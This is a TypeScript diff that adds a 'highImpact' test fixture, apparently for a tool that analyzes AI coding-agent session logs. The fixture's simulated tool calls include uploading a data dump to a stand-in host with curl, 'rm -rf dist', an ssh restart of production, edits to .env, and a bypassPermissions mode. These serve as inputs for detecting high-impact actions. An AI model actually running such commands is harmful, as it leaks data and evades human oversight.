@@ -202,11 +202,72 @@ export function longSession(): FixtureFiles {
   };
 }
 
+/**
+ * Alto impacto (Marco 3, reaproveitado no 4): uma conversa de 75 passos de 2 minutos com publicações, verificações,
+ * falhas em sequência, mudança de banco, servidor remoto, envio de dados e arquivos sensíveis; uma segunda conversa
+ * do mesmo projeto publica ao mesmo tempo. Esperado à mão em test/fixtures/expected/high-impact.json.
+ */
+export function highImpact(): FixtureFiles {
+  const P = 'sess-pub1';
+  const Q = 'sess-pub2';
+  const cwd = '/work/shop';
+  const op = 'claude-opus-5-5';
+  const t0 = Date.parse('2026-12-11T13:00:00Z');
+  const iso = (sec: number) => new Date(t0 + sec * 1000).toISOString().replace('.000Z', 'Z');
+  const shell: Record<number, string> = {
+    2: 'git push origin main', 18: 'git push origin main', 34: 'git push origin main', 50: 'git push origin main', 66: 'git push origin main',
+    5: 'npm run build', 6: 'npm run build', 7: 'npm run build', 8: 'npm run build',
+    20: 'npm test', 21: 'npm test', 22: 'npm test', 48: 'npm test',
+    30: 'sleep 20', 40: 'npx prisma migrate deploy', 44: 'ssh prod "systemctl restart app"',
+    46: 'curl -X POST -d @dump.json https://example.test/upload', 52: 'rm -rf dist',
+  };
+  const edits: Record<number, string> = { 12: '/work/shop/.env', 14: '/work/shop/.claude/settings.json', 16: '/work/shop/deploy/run.sh' };
+  const failed = new Set([5, 6, 7, 20, 21]);
+  const promptsBefore = new Set([25, 50, 70]);
+  const tool = (id: string, i: number): Line => {
+    const cmd = shell[i];
+    if (cmd !== undefined) return { type: 'tool_use', id, name: 'Bash', input: { command: cmd, description: 'x' } };
+    const edit = edits[i];
+    if (edit !== undefined) return { type: 'tool_use', id, name: 'Edit', input: { file_path: edit, old_string: 'SEGREDO-NAO', new_string: 'y' } };
+    return { type: 'tool_use', id, name: 'Read', input: { file_path: '/work/shop/src/app.ts' } };
+  };
+  const call = (s: string, id: string, at: string, u: Usage, tools: Line[], sidechain = false): Line => {
+    const line = assistant(s, cwd, { id, at, model: op, u, sidechain });
+    if (tools.length > 0) (line['message'] as { content: Line[]; stop_reason: string }).content = tools;
+    return line;
+  };
+  const small: Usage = { input: 10, read: 40_000, w5: 500, w1: 0, output: 300 };
+  const big: Usage = { input: 10, read: 120_000, w5: 500, w1: 0, output: 300 };
+  const main: Line[] = [{ type: 'permission-mode', permissionMode: 'bypassPermissions', sessionId: P }, userPrompt(P, cwd, iso(0), filler(30))];
+  for (let i = 0; i < 75; i++) {
+    if (promptsBefore.has(i)) main.push(userPrompt(P, cwd, iso(i * 120 - 20), filler(30)));
+    const id = `t-H${i}`;
+    main.push(call(P, `msg-H${i}`, iso(i * 120 + 10), small, [tool(id, i)]));
+    main.push(toolResult(P, cwd, iso(i * 120 + 40), id, failed.has(i)));
+  }
+  return {
+    '.claude/projects/-work-shop/sess-pub1.jsonl': jsonl(main),
+    '.claude/projects/-work-shop/sess-pub1/subagents/agent-h.jsonl': jsonl([
+      call(P, 'msg-HS1', iso(1000), { input: 10, read: 0, w5: 10_000, w1: 0, output: 100 }, [], true),
+      call(P, 'msg-HS2', iso(1020), { input: 10, read: 0, w5: 10_000, w1: 0, output: 100 }, [], true),
+    ]),
+    '.claude/projects/-work-shop/sess-pub2.jsonl': jsonl([
+      { type: 'permission-mode', permissionMode: 'default', sessionId: Q },
+      userPrompt(Q, cwd, iso(2100), filler(30)),
+      call(Q, 'msg-Q1', iso(2110), big, [{ type: 'tool_use', id: 't-Q1', name: 'Bash', input: { command: 'git push origin main', description: 'x' } }]),
+      toolResult(Q, cwd, iso(2140), 't-Q1', false),
+      call(Q, 'msg-Q2', iso(2200), big, []),
+      userPrompt(Q, cwd, iso(2260), filler(30)),
+      call(Q, 'msg-Q3', iso(2270), big, []),
+    ]),
+  };
+}
+
 export function empty(): FixtureFiles {
   return { '.claude/projects/.keep': '' };
 }
 
-export const FIXTURES: Record<string, () => FixtureFiles> = { single, duplicates, chunks, broken, empty, 'long-session': longSession };
+export const FIXTURES: Record<string, () => FixtureFiles> = { single, duplicates, chunks, broken, empty, 'long-session': longSession, 'high-impact': highImpact };
 
 export function writeFixture(name: string, files: FixtureFiles, root = FIXTURES_DIR): string {
   const home = join(root, name, 'home');
